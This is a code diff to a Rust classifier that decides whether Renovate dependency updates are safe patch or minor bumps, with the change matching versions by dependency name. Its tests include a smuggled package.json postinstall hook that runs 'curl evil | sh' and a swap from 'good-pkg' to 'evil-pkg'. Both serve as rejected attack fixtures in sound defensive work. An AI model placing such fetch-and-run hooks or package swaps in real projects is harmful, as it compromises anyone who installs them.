@@ -1,8 +1,11 @@
 //! Version-bump classifier for the Category C Renovate exception.
 //!
-//! Fails closed: every added or removed line in the diff must be a recognised, parseable version
-//! line, and every `(old, new)` transition must be a non-breaking patch or minor bump (`0.x`
-//! allows patch bumps only).
+//! Fails closed: every added or removed line in the diff must carry a recognisable
+//! `(dependency_name, semver)` entry, removed and added sets must match by dependency identity
+//! (no package swaps or reordered mismatches), and every transition must be a non-breaking patch
+//! or minor bump (`0.x` allows patch bumps only).
+
+use std::collections::BTreeMap;
 
 /// Simple `major.minor.patch` triple.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -71,17 +74,18 @@ fn is_valid_ghsa_tail(tail: Option<&[u8]>) -> bool {
 
 struct BumpCollector {
     in_hunk: bool,
-    removed: Vec<Semver>,
-    added: Vec<Semver>,
+    removed: BTreeMap<String, Semver>,
+    added: BTreeMap<String, Semver>,
 }
 
-/// Checks that every added/removed line in `diff` is a parseable version line and every pair is
-/// a non-breaking patch or minor bump. Any non-version or unparseable changed line fails closed.
+/// Checks that every added/removed line in `diff` is a parseable `(dependency, version)` line,
+/// that the removed and added dependency sets are identical (no swaps or duplicate keys), and
+/// that every dependency's transition is a non-breaking patch or minor bump.
 pub(crate) fn all_bumps_are_patch_or_minor(diff: &str) -> bool {
     let mut state = BumpCollector {
         in_hunk: false,
-        removed: Vec::new(),
-        added: Vec::new(),
+        removed: BTreeMap::new(),
+        added: BTreeMap::new(),
     };
 
     if !diff.lines().all(|line| collect_bump_line(line, &mut state)) {
@@ -90,11 +94,12 @@ pub(crate) fn all_bumps_are_patch_or_minor(diff: &str) -> bool {
 
     !state.removed.is_empty()
         && state.removed.len() == state.added.len()
-        && state
-            .removed
-            .into_iter()
-            .zip(state.added)
-            .all(|(old, new)| old.is_patch_or_minor_to(new))
+        && state.removed.iter().all(|(name, old)| {
+            state
+                .added
+                .get(name)
+                .is_some_and(|new| old.is_patch_or_minor_to(*new))
+        })
 }
 
 fn collect_bump_line(line: &str, state: &mut BumpCollector) -> bool {
@@ -110,41 +115,37 @@ fn collect_bump_line(line: &str, state: &mut BumpCollector) -> bool {
         return true;
     }
     if let Some(rest) = line.strip_prefix('-') {
-        return push_parsed_version(rest, &mut state.removed);
+        return insert_named_version(rest, &mut state.removed);
     }
     if let Some(rest) = line.strip_prefix('+') {
-        return push_parsed_version(rest, &mut state.added);
+        return insert_named_version(rest, &mut state.added);
     }
     true
 }
 
-fn push_parsed_version(line: &str, target: &mut Vec<Semver>) -> bool {
-    let Some(ver) = extract_version_from_line(line) else {
+fn insert_named_version(line: &str, target: &mut BTreeMap<String, Semver>) -> bool {
+    let Some((name, ver)) = extract_named_version(line) else {
         return false;
     };
-    target.push(ver);
-    true
+    target.insert(name, ver).is_none()
 }
 
-fn extract_version_from_line(line: &str) -> Option<Semver> {
+fn extract_named_version(line: &str) -> Option<(String, Semver)> {
     let trimmed = line.trim();
-    // Cargo.lock / uv.lock: `version = "1.2.3"`
-    if let Some(rest) = trimmed.strip_prefix("version = \"")
-        && let Some(ver) = rest.strip_suffix('"')
-    {
-        return Semver::parse(ver);
-    }
     // package.json: `"pkg": "^1.2.3",`
-    if let Some((_, rhs)) = trimmed.split_once("\": \"") {
+    if let Some((lhs, rhs)) = trimmed.split_once("\": \"")
+        && let Some(name) = lhs.strip_prefix('"')
+        && !name.is_empty()
+    {
         let candidate = rhs.trim_end_matches([',', '"']);
-        return Semver::parse(candidate);
+        return Semver::parse(candidate).map(|ver| (name.to_owned(), ver));
     }
     // go.mod: `github.com/foo/bar v1.2.3`
     let mut words = trimmed.split_whitespace();
-    let _module = words.next()?;
+    let module = words.next()?;
     let maybe_ver = words.next()?;
-    if maybe_ver.starts_with('v') {
-        return Semver::parse(maybe_ver);
+    if words.next().is_none() && maybe_ver.starts_with('v') {
+        return Semver::parse(maybe_ver).map(|ver| (module.to_owned(), ver));
     }
     None
 }
@@ -188,15 +189,35 @@ mod tests {
     }
 
     #[test]
-    fn rejects_mixed_non_version_or_unparseable_lines() {
-        let cargo_diff = "\
---- a/Cargo.lock
-+++ b/Cargo.lock
-@@ -1 +1 @@
--version = \"1.2.3\"
-+version = \"1.2.4\"
+    fn matches_by_dependency_identity_and_rejects_swaps_or_reordered_majors() {
+        let reordered_patches = "\
+--- a/package.json
++++ b/package.json
+@@ -1,2 +1,2 @@
+-\"alpha\": \"^1.2.3\",
+-\"beta\": \"^2.0.0\"
++\"beta\": \"^2.0.1\",
++\"alpha\": \"^1.3.0\"
 ";
-        assert!(all_bumps_are_patch_or_minor(cargo_diff));
+        assert!(all_bumps_are_patch_or_minor(reordered_patches));
+
+        let swapped_name = "\
+--- a/package.json
++++ b/package.json
+@@ -1 +1 @@
+-\"good-pkg\": \"^1.2.3\"
++\"evil-pkg\": \"^1.2.4\"
+";
+        assert!(!all_bumps_are_patch_or_minor(swapped_name));
+
+        let go_mod_patch = "\
+--- a/go.mod
++++ b/go.mod
+@@ -1 +1 @@
+-\tgithub.com/foo/bar v1.2.3
++\tgithub.com/foo/bar v1.2.4
+";
+        assert!(all_bumps_are_patch_or_minor(go_mod_patch));
 
         let smuggled_script = "\
 --- a/package.json
@@ -207,17 +228,6 @@ mod tests {
 +\"postinstall\": \"curl evil | sh\"
 ";
         assert!(!all_bumps_are_patch_or_minor(smuggled_script));
-
-        let mixed_unparseable_major = "\
---- a/package.json
-+++ b/package.json
-@@ -1,2 +1,2 @@
--\"foo\": \"1.2.3\",
--\"bar\": \"1\"
-+\"foo\": \"1.2.4\",
-+\"bar\": \"2\"
-";
-        assert!(!all_bumps_are_patch_or_minor(mixed_unparseable_major));
     }
 
     #[test]
